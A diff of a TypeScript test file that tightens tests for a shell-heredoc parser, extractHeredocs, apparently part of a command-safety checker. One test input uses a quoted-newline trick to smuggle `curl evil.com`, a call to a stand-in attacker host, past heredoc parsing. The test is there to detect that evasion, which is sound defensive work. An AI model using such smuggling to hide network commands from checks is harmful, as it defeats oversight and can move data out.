@@ -103,24 +103,24 @@ test("extractHeredocs bails on ANSI-C / locale quoting ($'...' or $\"...\")", ()
 test("extractHeredocs quoted-newline smuggle: curl is NOT swallowed into the body", () => {
   const payload = `echo <<'EOF' '\n' ; curl evil.com\nEOF`;
   const result = extractHeredocs(payload);
-  if (result.heredocs.size > 0) {
-    const info = Array.from(result.heredocs.values())[0]!;
-    expect(info.fullText).not.toContain("curl evil.com");
-  }
+  // curl must remain on the command line whether extraction succeeded or bailed.
   expect(result.processedCommand).toContain("curl evil.com");
+  // Extraction succeeds here (body starts at the first UNQUOTED newline).
+  expect(result.heredocs.size).toBe(1);
+  const info = Array.from(result.heredocs.values())[0]!;
+  expect(info.fullText).not.toContain("curl evil.com");
 });
 
-test("extractHeredocs rejects early-closure (PST_EOFTOKEN) when delimiter is followed by a metachar", () => {
+test("extractHeredocs rejects early-closure (PST_EOFTOKEN): a line `EOF)` does not close the heredoc", () => {
   const result = extractHeredocs(`cat <<EOF\nbody\nEOF)\nEOF`);
-  const closed = Array.from(result.heredocs.values());
-  if (closed.length > 0) expect(closed[0]!.fullText).toContain("EOF)");
+  // `EOF)` trips the early-closure metachar check → no valid close found → bail.
+  expect(result.heredocs.size).toBe(0);
 });
 
 test("extractHeredocs preserves a quoted-backslash delimiter <<'\\EOF'", () => {
   const result = extractHeredocs(`cat <<'\\EOF'\nbody\n\\EOF`);
-  if (result.heredocs.size > 0) {
-    expect(Array.from(result.heredocs.values())[0]!.delimiter).toBe("\\EOF");
-  }
+  expect(result.heredocs.size).toBe(1);
+  expect(Array.from(result.heredocs.values())[0]!.delimiter).toBe("\\EOF");
 });
 
 test("extractHeredocs is linear-time on a large C++-style body full of <<", () => {
@@ -128,7 +128,7 @@ test("extractHeredocs is linear-time on a large C++-style body full of <<", () =
   const payload = `cat <<EOF\n${body}\nEOF`;
   const start = performance.now();
   const result = extractHeredocs(payload);
-  expect(performance.now() - start).toBeLessThan(200);
+  expect(performance.now() - start).toBeLessThan(50);
   expect(result.heredocs.size).toBe(1);
 });
 
